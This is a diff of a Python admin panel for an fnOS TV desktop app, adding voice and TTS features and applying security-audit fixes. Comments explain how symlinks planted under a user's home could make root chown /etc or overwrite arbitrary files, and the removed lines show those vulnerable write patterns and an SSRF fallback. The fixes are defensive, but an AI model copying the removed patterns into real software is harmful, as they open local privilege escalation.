@@ -680,7 +1355,7 @@ def voice_patch(current, data):
         pass
     patch = {}
     for key in ("engine", "http_url", "http_model", "http_language",
-                "response_path", "command", "vosk_model",
+                "response_path", "command", "vosk_model", "sense_model",
                 "mock_text", "device", "wake_word", "wake_reply"):
         if key in data:
             patch[key] = str(data[key]).strip()
@@ -694,8 +1369,8 @@ def voice_patch(current, data):
     if len(reply) > 24:
         raise ValueError("唤醒回应语最多 24 个字")
     engine = str(patch.get("engine", current.get("engine")) or "auto")
-    if engine not in ("auto", "http", "command", "vosk", "mock"):
-        raise ValueError("引擎必须是 auto/http/command/vosk/mock")
+    if engine not in ("auto", "http", "command", "vosk", "sensevoice", "mock"):
+        raise ValueError("引擎必须是 auto/http/command/vosk/sensevoice/mock")
     url = str(patch.get("http_url", current.get("http_url")) or "").strip()
     if url and not (url.startswith("http://") or url.startswith("https://")):
         raise ValueError("识别服务地址只支持 http/https")
@@ -703,12 +1378,21 @@ def voice_patch(current, data):
         raise ValueError("选了 HTTP 引擎，必须填 /v1/audio/transcriptions 地址")
     if engine == "command" and not str(patch.get("command", current.get("command")) or "").strip():
         raise ValueError("选了命令引擎，必须填命令模板（用 {wav} 占位）")
-    if engine == "vosk" and not str(patch.get("vosk_model", current.get("vosk_model")) or "").strip():
-        raise ValueError("选了 Vosk 引擎，必须填模型目录")
+    # Vosk 是兜底：目录留空就直接指向随包内置那份。以前这里非让人手填，
+    # 而输入框的 placeholder 还是旧路径，照着填必然加载失败。
+    vosk_dir = str(patch.get("vosk_model", current.get("vosk_model")) or "").strip()
+    if engine == "vosk" and not vosk_dir:
+        if os.path.isdir(VOICE_VOSK_DIR):
+            patch["vosk_model"] = VOICE_VOSK_DIR
+        else:
+            raise ValueError("随包 Vosk 模型缺失，请重新安装本应用")
+    if engine == "sensevoice" and not sense_model_ready():
+        raise ValueError("SenseVoice 还没下载完：请先到「语音模型」里点下载，"
+                         "或者把引擎选回 Vosk")
     nums = {
         "http_timeout": (5, 120), "threshold_db": (-80, 0), "silence_ms": (300, 5000),
         "min_speech_ms": (200, 5000), "max_seconds": (3, 60),
-        "no_speech_timeout": (2, 30),
+        "no_speech_timeout": (2, 30), "sense_threads": (1, 8),
     }
     for key, (lo, hi) in nums.items():
         if key in data:
@@ -777,23 +1461,11 @@ def count_live_channels(src):
             return n
     except Exception as exc:      # noqa: BLE001
         log("面板直接拉取直播源失败：%r" % (exc,))
-    try:
-        import urllib.request
-        import urllib.parse
-        q = urllib.parse.urlencode({"src": src})
-        url = "http://127.0.0.1:8765/api/channels?" + q
-        deadline = time.time() + M3U_FETCH_DEADLINE
-        with urllib.request.urlopen(url, timeout=25) as resp:
-            raw = _read_capped(resp, MAX_M3U_BYTES, deadline)
-        if raw is None:
-            log("直播后端返回超过 %d 字节，已拒绝" % MAX_M3U_BYTES)
-            return -1
-        data = json.loads(raw.decode("utf-8", "replace"))
-        chans = data.get("channels") if isinstance(data, dict) else None
-        return len(chans) if isinstance(chans, list) else -1
-    except Exception as exc:      # noqa: BLE001 — 网络问题不能拖垮面板
-        log("直播源校验失败：%r" % (exc,))
-        return -1
+    # 审计 v2 F-19B：原来这里会退回去调 `127.0.0.1:8765/api/channels?src=...`，
+    # 而那个接口现在只接受「配置里那一个源」（否则就是一个本机 SSRF 代理）。
+    # 同一台机器、同一个 root、同一套 urllib，面板拉不到的源后端也拉不到，
+    # 这条兜底本来就没有实际收益，直接去掉，别为了它把一条 SSRF 口子留着。
+    return -1
 TV_SESSION = "/usr/local/bin/fnos-tv-session"
 TV_XSESSIONS = "/usr/share/xsessions/fnos-tv.desktop"
 TV_APPS_CONF = os.path.join(PKGETC, "tv_apps.json")
@@ -1177,6 +1849,9 @@ DEFAULTS = {
     # 相册代理也复用同一份凭据；不用在电视上敲键盘）
     "nas_user": "",
     "nas_pass": "",
+    # 回答语音的音色（edge-tts 的 ShortName）。留空=默认 zh-CN-XiaoxiaoNeural。
+    # 只有播音腔用得上；克隆声线/机械音的配置不在这里。
+    "tts_voice": "",
 }
 
 USERNAME_RE = re.compile(r"^[a-z_][a-z0-9_-]{0,31}$")
@@ -1387,20 +2062,17 @@ def write_media_tv_config(patch):
         raise RuntimeError("没找到影视TV的配置目录：先在电视上打开一次「影视TV」再回来")
     data, _u, _p = read_media_tv_config()
     data.update({k: v for k, v in patch.items() if v is not None})
-    os.makedirs(os.path.dirname(path), exist_ok=True)
-    tmp = path + ".tmp"
-    with open(tmp, "w", encoding="utf-8") as fh:
-        json.dump(data, fh, ensure_ascii=False, indent=2)
+    # 审计 2026-12-09（F-07）：旧实现固定写 config.json.tmp，再 chown +
+    # os.replace。桌面用户把 .tmp 预置成指向 /etc/xxx 的链接，root 写完
+    # replace 之后，配置路径上就留下一个指向该文件的活链接（不是一次性
+    # 覆盖：以后每次 root 写配置都会穿过它）。现在随机临时名 + O_EXCL。
     try:
         ent = pwd.getpwnam(user)
-        os.chown(tmp, ent.pw_uid, ent.pw_gid)
-    except (KeyError, OSError):
-        pass
-    try:
-        os.chmod(tmp, 0o600)
-    except OSError:
-        pass
-    os.replace(tmp, path)
+        uid, gid = ent.pw_uid, ent.pw_gid
+    except KeyError:
+        uid = gid = None
+    safe_paths.write_file(path, json.dumps(data, ensure_ascii=False, indent=2),
+                          mode=0o600, uid=uid, gid=gid, log=log)
     return data, user, path
 
 
@@ -1465,6 +2137,23 @@ def read_conf():
     return conf
 
 
+# ---------------------------------------------------------------- 脱敏
+# 审计 v2 F-12（2026-12-09）：只给 /api/config 清了 panel_pwd/nas_pass，
+# /api/status 直接把 `dict({k: conf[k] for k in DEFAULTS})` 序列化出去，
+# NAS 账号密码原样回显。默认空密码时就等于"内网谁都能读到 NAS 口令"。
+# 现在两条响应共用这一处脱敏，新增敏感键只要加进 SECRET_CONF_KEYS。
+SECRET_CONF_KEYS = ("panel_pwd", "nas_pass")
+
+
+def redact_conf(conf):
+    """把敏感字段换成空串，另给一个 <key>_set 布尔表示「存没存」。"""
+    out = dict(conf)
+    for key in SECRET_CONF_KEYS:
+        out["%s_set" % key] = bool(str(conf.get(key) or ""))
+        out[key] = ""
+    return out
+
+
 def album_cred_file(conf=None):
     """相册凭据文件路径：跟随配置里的桌面用户，而不是写死 tvuser。
 
@@ -1483,6 +2172,13 @@ def apply_album_creds(conf):
 
     相册（8766）和 TV 启动器的「免登录预热」都读这个文件，所以用户只要在
     飞牛TV桌面面板里填一次，电视上就再也不用输密码。
+
+    审计 2026-12-09（F-03）：旧实现用固定的 credentials.json.part 写，
+    再 chown 凭据目录 —— 两处都跟随符号链接。桌面用户预先把 .part 做成
+    指向任意 root 文件的链接，root 就会把那个文件截断写成 JSON、并把属主
+    改成他；把 ~/.cache/fnos-tv-album 做成指向 /etc 的链接，root 就把 /etc
+    chown 给他。现在走 safe_paths：父目录逐级 O_NOFOLLOW，文件随机名 +
+    O_EXCL，属主用 fchown 作用在 fd 上。
     """
     user = str(conf.get("nas_user") or "").strip()
     password = conf.get("nas_pass") or ""      # 别叫 pwd：会遮蔽 pwd 模块
@@ -1490,23 +2186,21 @@ def apply_album_creds(conf):
     try:
         if not user or not password:
             return True
-        os.makedirs(os.path.dirname(cred_file), exist_ok=True)
-        tmp = cred_file + ".part"
-        with open(tmp, "w", encoding="utf-8") as fh:
-            json.dump({"username": user, "password": password}, fh, ensure_ascii=False)
-            fh.write("\n")
-        os.chmod(tmp, 0o600)
-        try:
-            owner = str(conf.get("user") or "").strip() or detect_user()
-            pw = pwd.getpwnam(owner)
-            os.chown(tmp, pw.pw_uid, pw.pw_gid)
-            os.chown(os.path.dirname(cred_file), pw.pw_uid, pw.pw_gid)
-        except (KeyError, OSError):
-            pass
-        os.replace(tmp, cred_file)
+        owner = str(conf.get("user") or "").strip() or detect_user()
+        pw = pwd.getpwnam(owner)
+        body = json.dumps({"username": user, "password": password},
+                          ensure_ascii=False) + "\n"
+        safe_paths.write_file(cred_file, body, mode=0o600,
+                              uid=pw.pw_uid, gid=pw.pw_gid, dir_mode=0o700,
+                              log=log)
         log("相册自动登录账号已更新：%s" % user)
         return True
-    except OSError as exc:
+    except safe_paths.UnsafePath as exc:
+        # 相册目录被换成链接：拒绝写入并留痕。宁可让电视端要求登录，
+        # 也不能让 root 顺着链接去写别处的文件。
+        log("相册凭据目录不安全，已拒绝写入：%s" % exc)
+        return False
+    except (OSError, KeyError) as exc:
         log("写相册凭据失败：%r" % (exc,))
         return False
 
@@ -1534,6 +2228,76 @@ def write_conf(values):
     atomic_write(CONF_PATH, body, mode=0o600)
     if str(conf.get("panel_pwd", "")) != old_pwd:
         TOKENS.clear()
+
+
+# ---------------------------------------------------------------- 回答语音
+# 面板只负责「选哪个音色」，合成与播放都在电视那头（启动器进程里有音频会话）。
+# 音色是微软 edge-tts 的 ShortName，真机用 list_voices 核对过都在线。
+TTS_VOICES = (
+    ("zh-CN-XiaoxiaoNeural", "晓晓 · 女 · 标准播音（默认）"),
+    ("zh-CN-YunyangNeural", "云扬 · 男 · 新闻播报"),
+    ("zh-CN-YunjianNeural", "云健 · 男 · 解说腔"),
+    ("zh-CN-YunxiNeural", "云希 · 男 · 年轻"),
+    ("zh-CN-YunxiaNeural", "云夏 · 男 · 少年"),
+    ("zh-CN-XiaoyiNeural", "晓伊 · 女 · 柔和"),
+    ("zh-CN-liaoning-XiaobeiNeural", "晓北 · 女 · 东北腔"),
+    ("zh-CN-shaanxi-XiaoniNeural", "晓妮 · 女 · 陕西腔"),
+    ("zh-TW-HsiaoChenNeural", "晓臻 · 女 · 台湾腔"),
+)
+TTS_VOICE_DEFAULT = "zh-CN-XiaoxiaoNeural"
+
+
+def tts_voice_current():
+    voice = str(read_conf().get("tts_voice") or "").strip()
+    return voice or TTS_VOICE_DEFAULT
+
+
+def tts_voices_payload(current):
+    """目录 + 当前值（当前值是手填的自定义音色时也列出来，别让它消失）。"""
+    items = [{"id": vid, "label": label} for vid, label in TTS_VOICES]
+    if current and current not in [i["id"] for i in items]:
+        items.insert(0, {"id": current, "label": current + "（自定义）"})
+    return items
+
+
+def tts_status_payload():
+    current = tts_voice_current()
+    if tts_engine is None:
+        return {"ok": False, "available": False,
+                "error": "语音模块未加载：%s" % TTS_IMPORT_ERROR,
+                "voice": current, "voices": tts_voices_payload(current)}
+    st = dict(tts_engine.status())
+    st.update({"ok": True, "available": True, "voice": current,
+               "voices": tts_voices_payload(current),
+               "cloned": bool(st.get("cloned"))})
+    return st
+
+
+def ctl_speak(text):
+    """让电视念一句试听：控制口归桌面用户所有，面板是 root 才连得上。"""
+    user = str(read_conf().get("user") or "").strip() or detect_user()
+    try:
+        uid = pwd.getpwnam(user).pw_uid
+    except KeyError:
+        uid = os.getuid()
+    path = "/tmp/fnos-tv-ctl-%d" % uid
+    payload = json.dumps({"t": "speak", "text": text}, ensure_ascii=False)
+    try:
+        sock = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+        sock.settimeout(3)
+        sock.connect(path)
+        sock.sendall(payload.encode("utf-8"))
+        reply = sock.recv(4096).decode("utf-8", "ignore")
+        sock.close()
+    except OSError as exc:
+        return None, "连不上电视那头（%s）：桌面没在跑？" % (exc,)
+    try:
+        data = json.loads(reply) if reply else {}
+    except ValueError:
+        data = {}
+    if not data.get("ok"):
+        return None, str(data.get("error") or "电视没有回应")
+    return data, ""
 
 
 def validate(values):
@@ -2086,34 +2850,92 @@ def _gateway_upstream_state():
     return state
 
 
-def ensure_gateway_upstream():
-    """装完之后确认统一网关里确实有这条上游，缺了就重启网关重新注册。"""
+APP_REKICK_UNIT = "fnos-tv-gwfix"
+APP_REKICK_STAMP = os.path.join("/var/lib/fnos-desktop", "gateway-rekick.ts")
+
+
+def _schedule_app_rekick(delay=20, cooldown=900):
+    """安排一次「先停后起」本应用，让 sac 重新推一次 upstream register。
+
+    为什么不是重启网关：实测 kankan 2026-12-09 上重启 trim_http_cgi 不产生
+    register 事件（日志里最后一条还是 remove，网关里依旧没有这条路由）；
+    对一个 running 的应用只发 start 也是 no-op（"is already started"）；
+    只有 stop + start 会真的注册回来（20:33:18 那条 register 就是这么来的）。
+    这个动作会停掉面板本身，所以必须交给独立的 systemd 瞬时单元去做 ——
+    它不在本应用的 cgroup 里，面板被停掉不会把它一起带走。
+    """
+    try:
+        now = time.time()
+        last = None
+        try:
+            with open(APP_REKICK_STAMP, encoding="utf-8") as fh:
+                last = float(fh.read().strip())
+        except (OSError, ValueError):
+            pass
+        if last is not None and now - last < cooldown:
+            log("网关路由仍缺，但 %d 秒内刚重拉过应用，先等 sac 自己补"
+                % cooldown)
+            return False
+        os.makedirs(os.path.dirname(APP_REKICK_STAMP), exist_ok=True)
+        with open(APP_REKICK_STAMP, "w", encoding="utf-8") as fh:
+            fh.write("%.0f" % now)
+        rc, out = run(["systemd-run", "--unit", APP_REKICK_UNIT,
+                       "--description", "fnos-tv 网关路由重注册",
+                       "--collect", "/bin/sh", "-c",
+                       "sleep %d; appcenter-cli stop fnos-desktop; sleep 2; "
+                       "appcenter-cli start fnos-desktop" % delay], timeout=30)
+        log("网关路由缺失：已安排 %d 秒后停/起本应用让 sac 重新注册（rc=%s %s）"
+            % (delay, rc, (out or "").strip()[:80]))
+        return rc == 0
+    except Exception as exc:                   # noqa: BLE001
+        log("安排应用重拉失败：%r" % (exc,))
+        return False
+
+
+def _gateway_restart():
+    """重启网关让它按数据库里的 entry 重新读一遍，返回是否读到注册。"""
+    log("统一网关里没有 %s（应用中心停应用时摘掉了），重启网关让它重新注册" % GATEWAY_PREFIX)
+    run(["systemctl", "restart", GATEWAY_UNIT], timeout=90)
+    for _ in range(20):
+        time.sleep(1.5)
+        if _gateway_upstream_state() == "registered":
+            return True
+    return False
+
+
+def ensure_gateway_upstream(settle=12, tries=2):
+    """装完之后确认统一网关里确实有这条上游，缺了就重启网关重新注册。
+
+    只看一眼不够。摘上游的动作是异步的：真机实测 20:04:32 装完已经
+    upstream register，20:04:42 才补来一条 upstream remove（卸载那一侧的
+    队列晚到十秒），于是当次核对读到 registered 就放过去了，两分钟后手机
+    App 点开只有一句 Not Found。所以这里留一个沉降窗口（settle 秒，每 2 秒
+    复核一次），窗口内最后一条是 remove 就重启，最多重试 tries 次。
+    """
     state = _gateway_upstream_state()
     if state == "unknown":
         log("网关注册状态读不到（journalctl 无输出），跳过核对")
         return True
+    rounds = max(1, int(settle // 2))
+    restarted = 0
+    for i in range(rounds):
+        if state == "missing" and tries > 0:
+            tries -= 1
+            state = "registered" if _gateway_restart() else "missing"
+            if state == "missing":
+                break
+            restarted += 1
+            log("统一网关已重新注册 %s（第 %d 次重启）" % (GATEWAY_PREFIX, restarted))
+        if i + 1 < rounds:
+            time.sleep(2)
+            state = _gateway_upstream_state()
     if state == "registered":
         log("统一网关已注册 %s" % GATEWAY_PREFIX)
         return True
-    log("统一网关里没有 %s（应用中心停应用时摘掉了），重启网关让它重新注册" % GATEWAY_PREFIX)
-    run(["systemctl", "restart", GATEWAY_UNIT], timeout=90)
-    for _ in range(10):
-        time.sleep(1.5)
-        state = _gateway_upstream_state()
-        if state == "registered":
-            log("统一网关已重新注册 %s" % GATEWAY_PREFIX)
-            return True
     log("统一网关仍未注册 %s，手机 App 里点开会是 Not Found；局域网 http://<NAS>:18620/ 仍可用"
         % GATEWAY_PREFIX)
+    _schedule_app_rekick()
     return True
-
-
-
-
-# 文件冲突导致永远装不上的包，会被我们钉住（apt-mark hold）。
-# 状态落在固定目录，安装期的 PKGVAR 是临时目录（/tmp/panel-*），不可用。
-CONFLICT_STATE_DIR = "/var/lib/fnos-desktop"
-CONFLICT_HOLD_LIST = os.path.join(CONFLICT_STATE_DIR, "apt-held.txt")
 
 
 def _path_owner(path):
@@ -2144,6 +2966,14 @@ def find_file_conflicts(packages):
         if owner and owner != pkg:
             hits.append((pkg, owner))
     return hits
+
+
+# apt-mark hold 的记录文件。这两个名字以前只在「想钉住」的那个函数里用到，
+# 定义却被删了：laomi 2026-12-09 21:28 装 2.5.10 时，步骤 6「安装 X 与登录
+# 管理器」直接抛 name 'CONFLICT_HOLD_LIST' is not defined，整个安装中止——
+# 表现就是 lightdm 压根没装上、开机自启关着、电视那头一片黑。
+CONFLICT_STATE_DIR = "/var/lib/fnos-desktop/apt-holds"
+CONFLICT_HOLD_LIST = os.path.join(CONFLICT_STATE_DIR, "holds.txt")
 
 
 def hold_conflicts(packages=None):
@@ -2327,6 +3157,14 @@ def ensure_user_home(user):
         log("已创建家目录 %s 并设置属主为 %s" % (home, user))
     if user_home_writable(user):
         return True
+    # 家目录本身被做成链接就不碰：/home 是 root 的，正常用户改不了这一层，
+    # 真出现链接说明系统布局特殊或被改过，跟随它去 chown 正是 F-01 那条路。
+    try:
+        if stat.S_ISLNK(os.lstat(home).st_mode):
+            log("家目录 %s 是符号链接，跳过属主修正（不跟随链接）" % home)
+            return True
+    except OSError:
+        pass
     st = os.stat(home)
     log("家目录 %s 属主异常（uid=%d，应为 %s 的 uid=%d），"
         "会导致图形登录无法写入 ~/.Xauthority 而登录失败，正在修正（不递归）..."
@@ -2360,27 +3198,54 @@ USER_XDG_DIRS = (".config", ".cache", ".local", ".local/share", ".local/state",
 
 
 def ensure_user_xdg_dirs(user):
-    """确保用户家目录下的 XDG 基础目录存在且归该用户所有。"""
+    """确保用户家目录下的 XDG 基础目录存在且归该用户所有。
+
+    审计 2026-12-09（F-01）：旧实现用 isdir/stat/chown/chmod，全部跟随
+    符号链接。桌面用户把 ~/.config 换成指向 /etc 的链接，root 就会把 /etc
+    的属主改给他、权限 755 —— 本地提权原语。安装、升级（upgrade_callback
+    无条件重跑安装）都会触发。
+    现在逐级 O_NOFOLLOW 打开，遇到链接只告警跳过，属主/权限用 fchown/fchmod
+    作用在已打开的 fd 上。
+    """
     home = user_home(user)
     if not home:
         return True
     try:
-        uid = pwd.getpwnam(user).pw_uid
+        pw = pwd.getpwnam(user)
     except KeyError:
+        return True
+    if not safe_paths.is_plain_dir(home):
+        # 家目录本身是链接（或不存在）：交给 ensure_user_home 处理，
+        # 这里绝不去解析用户可控的链接。
+        log("家目录 %s 不是普通目录，跳过 XDG 目录修正" % home)
         return True
     fixed = []
     for rel in USER_XDG_DIRS:
         path = os.path.join(home, rel)
+        # 已经被做成链接的目录：只跳过，不去跟；日志留痕方便排查
         try:
-            if not os.path.isdir(path):
-                os.makedirs(path, 0o755, exist_ok=True)
-            st = os.stat(path)
-            if st.st_uid != uid:
-                os.chown(path, uid, -1)
-                os.chmod(path, 0o755)
-                fixed.append(rel)
+            st = os.lstat(path)
+        except OSError:
+            st = None
+        if st is not None and stat.S_ISLNK(st.st_mode):
+            log("XDG 目录 %s 是符号链接，已跳过（可能是被替换的提权尝试）" % path)
+            continue
+        before = st.st_uid if st is not None else None
+        try:
+            safe_paths.ensure_dir(path, mode=0o755, uid=pw.pw_uid, gid=pw.pw_gid,
+                                  fix_existing=True, log=log)
+        except safe_paths.UnsafePath as exc:
+            log("XDG 目录 %s 路径不安全，已跳过：%s" % (path, exc))
+            continue
         except OSError as exc:
             log("修正用户目录 %s 失败：%s" % (path, exc))
+            continue
+        try:
+            after = os.lstat(path).st_uid
+        except OSError:
+            continue
+        if before is not None and before != after:
+            fixed.append(rel)
     if fixed:
         log("已修正归属错误的用户目录：%s（属主 root 会导致桌面组件无法启动）"
             % " ".join(fixed))
@@ -2586,18 +3451,25 @@ def ensure_audio(user):
     except KeyError:
         return True
     autostart_dir = os.path.join(home, ".config", "autostart")
-    os.makedirs(autostart_dir, exist_ok=True)
     entry = os.path.join(autostart_dir, "fnos-desktop-audio.desktop")
-    if not os.path.exists(entry):
-        atomic_write(entry,
-                     "[Desktop Entry]\nType=Application\nName=FNOS Desktop Audio\n"
-                     "Exec=%s\nNoDisplay=true\nX-GNOME-Autostart-enabled=true\n" % AUDIO_HELPER,
-                     mode=0o644)
+    # 审计 2026-12-09（F-07 第 4 项）：这里原来是 makedirs + chown(目录)，
+    # ~/.config/autostart 若是链接，root 会把链接目标交出去。改走 safe_paths，
+    # 只修真实目录，不跟链接。
+    try:
+        safe_paths.ensure_dir(autostart_dir, mode=0o755, uid=uid,
+                              fix_existing=True, log=log)
+    except (safe_paths.UnsafePath, OSError) as exc:
+        log("autostart 目录不可用，跳过自启项：%s" % exc)
+        autostart_dir = ""
+    if autostart_dir and not os.path.exists(entry):
         try:
-            os.chown(entry, uid, -1)
-            os.chown(autostart_dir, uid, -1)
-        except OSError:
-            pass
+            safe_paths.write_file(
+                entry,
+                "[Desktop Entry]\nType=Application\nName=FNOS Desktop Audio\n"
+                "Exec=%s\nNoDisplay=true\nX-GNOME-Autostart-enabled=true\n" % AUDIO_HELPER,
+                mode=0o644, uid=uid, log=log)
+        except (safe_paths.UnsafePath, OSError) as exc:
+            log("写音频自启项失败：%s" % exc)
     unit_dir = os.path.join(home, ".config", "systemd", "user")
     for unit, target in (("pulseaudio.service", "default.target.wants"),
                         ("pulseaudio.socket", "sockets.target.wants")):
@@ -2847,7 +3719,7 @@ Icon=video-display
 # 多屏/分辨率变化没人兜底；也不能 Exec=openbox-session——openbox 只会跑
 # XDG autostart，启动器不在其中（真机实测：登录后只有 openbox 没有 UI）。
 # 所以由本脚本把两者串起来：后台起启动器，exec openbox 管窗口。
-TV_SESSION_BODY = '#!/bin/sh\n# 由 fnos-desktop 生成：fnos TV 会话入口\n#\n# 后端（直播 8765 / 相册 8766 / 光鸭反代 8767）改为**按需启动**：\n# 启动器在打开对应应用前拉起、首页空闲 5 分钟自动回收。\n# 常驻三个 Python 进程要 ~70MB 内存，而绝大多数时间电视只停在首页。\n#\n# 应用中心升级后 /usr/local/bin/fnos-tv-album 可能还是旧副本（实测出现过\n# album_client.py 缺 has_session，导致相册页「无法读取相册 / 服务未就绪」），\n# 启动前和后端目录对齐一次，避免手工/半升级造成的版本漂移。\n# 电视桌面不启用输入法（启动器里摘掉 IM 环境变量）\nALBUM_SRC=/usr/local/apps/@appcenter/fnos-desktop/www/album\nALBUM_DST=/usr/local/bin/fnos-tv-album\nif [ -d "$ALBUM_SRC" ] && [ -d "$ALBUM_DST" ]; then\n    for f in server.py album_client.py cdp_cookies.py fnos_login.py tls_pin.py tvuser.py; do\n        [ -f "$ALBUM_SRC/$f" ] || continue\n        cmp -s "$ALBUM_SRC/$f" "$ALBUM_DST/$f" || cp -f "$ALBUM_SRC/$f" "$ALBUM_DST/$f"\n    done\nfi\n# 清掉上次残留的后端进程：手动/异常退出时它们会继续占着端口，\n# 新会话启动再拉就会 bind: Address already in use。\npkill -f \'fnos-tv-live/server.py\' 2>/dev/null\npkill -f \'fnos-tv-album/server.py\' 2>/dev/null\npkill -f \'fnos-tv-guangya/server.py\' 2>/dev/null\npkill -f \'fnos-tv-files/server.py\' 2>/dev/null\nsleep 1\n# 遥控代理：手机的按键/触控板/音量/语音/打开应用全走它（18690）。\n# 以前会话里根本没有这一步 —— 装完桌面看着正常，手机遥控却是死的，\n# 得手工 setsid 起，一重启又没了。跟桌面同生共死才对。\n# token 落在 /tmp/tv-remote-token，面板每次转发前现读，两边永远一致。\npkill -f \'tv_remote_agent.py\' 2>/dev/null\n(\n    while :; do\n        /usr/bin/python3 /usr/local/apps/@appcenter/fnos-desktop/server/tv_remote_agent.py --port 18690 --token-file /tmp/tv-remote-token\n        sleep 3\n    done\n) &\n# 合成器：语音浮层的真透明（ARGB）只有存在合成器时才成立。没有合成器时\n# X 会直接忽略 alpha，浮层就是一块死黑，所以启动器发现没合成器会自动退回\n# 「抓屏磨砂」模式 —— 那条路不需要合成器，但边缘和实时性都差一档。\n# picom 优先（带 kernel/gaussian 真模糊，浮层是块磨砂玻璃），xcompmgr 只当\n# 退路（更轻，但只能硬透明）。两个都没装也不影响桌面启动。\nif command -v picom >/dev/null 2>&1; then\n    if ! pgrep -x picom >/dev/null 2>&1; then\n        cat > /tmp/fnos-tv-picom.conf <<\'PICOM\'\nbackend = "xrender";\nvsync = true;\nblur-background = true;\nblur-method = "kernel";\nblur-kernel = "gaussian";\nblur-radius = 10;\nblur-strength = 1;\nshadow = false;\nfading = false;\nPICOM\n        setsid picom --config /tmp/fnos-tv-picom.conf >/dev/null 2>&1 &\n        sleep 0.4\n    fi\nelif command -v xcompmgr >/dev/null 2>&1; then\n    pgrep -x xcompmgr >/dev/null 2>&1 || setsid xcompmgr -n -C >/dev/null 2>&1 &\nfi\n\n#\n# 启动器看门狗：自绘 kiosk 一旦异常退出就是整屏黑，遥控器怎么按都没反应，\n# 用户只能拔电源。所以这里用 restart 循环 + 3 秒退避兜底，并把退出码写进\n# 会话日志（~/.xsession-errors / journalctl）方便事后定位。\n(\n    while :; do\n        /usr/local/bin/fnos-tv-launcher\n        code=$?\n        # 不能用「退出码 >=128 就不重启」判断：真机验证时 kill -9 得到的是\n        # 137，同样属于异常退出，必须重启。唯一该停的情况是 X 会话已经没了\n        # （关机/注销），此时 xset 连不上，直接退出即可。\n        if ! xset q >/dev/null 2>&1; then\n            echo "[fnos-tv-session] X 已不可用，停止重启（code=$code）"\n            exit 0\n        fi\n        echo "[fnos-tv-session] launcher 退出（code=$code），3 秒后重启"\n        sleep 3\n    done\n) &\n# 窗口管理器配置：kiosk 窗口要作为「普通窗口 + 无边框」存在。\n# 不能用 Qt 的 FramelessWindowHint（xcb 会标成\n# _KDE_NET_WM_WINDOW_TYPE_OVERRIDE，openbox 当作不受管理的置顶\n# 窗口，mpv 的 --ontop 叠层会被压在下面）；也不能用 fullscreen\n# （全屏窗口在最高层）。改用 openbox 应用规则去边框。\nRC=/usr/local/bin/fnos-tv-openbox-rc.xml\nif [ -f "$RC" ]; then\n    exec openbox --config-file "$RC"\nfi\nexec openbox-session\n'
+TV_SESSION_BODY = '#!/bin/sh\n# 由 fnos-desktop 生成：fnos TV 会话入口\n#\n# 后端（直播 8765 / 相册 8766 / 光鸭反代 8767）改为**按需启动**：\n# 启动器在打开对应应用前拉起、首页空闲 5 分钟自动回收。\n# 常驻三个 Python 进程要 ~70MB 内存，而绝大多数时间电视只停在首页。\n#\n# 应用中心升级后 /usr/local/bin/fnos-tv-album 可能还是旧副本（实测出现过\n# album_client.py 缺 has_session，导致相册页「无法读取相册 / 服务未就绪」），\n# 启动前和后端目录对齐一次，避免手工/半升级造成的版本漂移。\n# 电视桌面不启用输入法（启动器里摘掉 IM 环境变量）\nALBUM_SRC=/usr/local/apps/@appcenter/fnos-desktop/www/album\nALBUM_DST=/usr/local/bin/fnos-tv-album\nif [ -d "$ALBUM_SRC" ] && [ -d "$ALBUM_DST" ]; then\n    for f in server.py album_client.py cdp_cookies.py fnos_login.py tls_pin.py tvuser.py; do\n        [ -f "$ALBUM_SRC/$f" ] || continue\n        cmp -s "$ALBUM_SRC/$f" "$ALBUM_DST/$f" || cp -f "$ALBUM_SRC/$f" "$ALBUM_DST/$f"\n    done\nfi\n# 清掉上次残留的后端进程：手动/异常退出时它们会继续占着端口，\n# 新会话启动再拉就会 bind: Address already in use。\npkill -f \'fnos-tv-live/server.py\' 2>/dev/null\npkill -f \'fnos-tv-album/server.py\' 2>/dev/null\npkill -f \'fnos-tv-guangya/server.py\' 2>/dev/null\npkill -f \'fnos-tv-files/server.py\' 2>/dev/null\nsleep 1\n# 遥控代理：手机的按键/触控板/音量/语音/打开应用全走它（18690）。\n# 以前会话里根本没有这一步 —— 装完桌面看着正常，手机遥控却是死的，\n# 得手工 setsid 起，一重启又没了。跟桌面同生共死才对。\n# token 落在桌面用户 ~/.local/state/fnos-tv/remote-token，面板每次转发前现读。\npkill -f \'tv_remote_agent.py\' 2>/dev/null\n(\n    while :; do\n        /usr/bin/python3 /usr/local/apps/@appcenter/fnos-desktop/server/tv_remote_agent.py --port 18690\n        sleep 3\n    done\n) &\n# 合成器：语音浮层的真透明（ARGB）只有存在合成器时才成立。没有合成器时\n# X 会直接忽略 alpha，浮层就是一块死黑，所以启动器发现没合成器会自动退回\n# 「抓屏磨砂」模式 —— 那条路不需要合成器，但边缘和实时性都差一档。\n# picom 优先（带 kernel/gaussian 真模糊，浮层是块磨砂玻璃），xcompmgr 只当\n# 退路（更轻，但只能硬透明）。两个都没装也不影响桌面启动。\nif command -v picom >/dev/null 2>&1; then\n    if ! pgrep -x picom >/dev/null 2>&1; then\n        cat > /tmp/fnos-tv-picom.conf <<\'PICOM\'\nbackend = "xrender";\nvsync = true;\nblur-background = true;\nblur-method = "kernel";\nblur-kernel = "gaussian";\nblur-radius = 10;\nblur-strength = 1;\nshadow = false;\nfading = false;\nPICOM\n        setsid picom --config /tmp/fnos-tv-picom.conf >/dev/null 2>&1 &\n        sleep 0.4\n    fi\nelif command -v xcompmgr >/dev/null 2>&1; then\n    pgrep -x xcompmgr >/dev/null 2>&1 || setsid xcompmgr -n -C >/dev/null 2>&1 &\nfi\n\n#\n# 启动器看门狗：自绘 kiosk 一旦异常退出就是整屏黑，遥控器怎么按都没反应，\n# 用户只能拔电源。所以这里用 restart 循环 + 3 秒退避兜底，并把退出码写进\n# 会话日志（~/.xsession-errors / journalctl）方便事后定位。\n(\n    while :; do\n        /usr/local/bin/fnos-tv-launcher\n        code=$?\n        # 不能用「退出码 >=128 就不重启」判断：真机验证时 kill -9 得到的是\n        # 137，同样属于异常退出，必须重启。唯一该停的情况是 X 会话已经没了\n        # （关机/注销），此时 xset 连不上，直接退出即可。\n        if ! xset q >/dev/null 2>&1; then\n            echo "[fnos-tv-session] X 已不可用，停止重启（code=$code）"\n            exit 0\n        fi\n        echo "[fnos-tv-session] launcher 退出（code=$code），3 秒后重启"\n        sleep 3\n    done\n) &\n# 窗口管理器配置：kiosk 窗口要作为「普通窗口 + 无边框」存在。\n# 不能用 Qt 的 FramelessWindowHint（xcb 会标成\n# 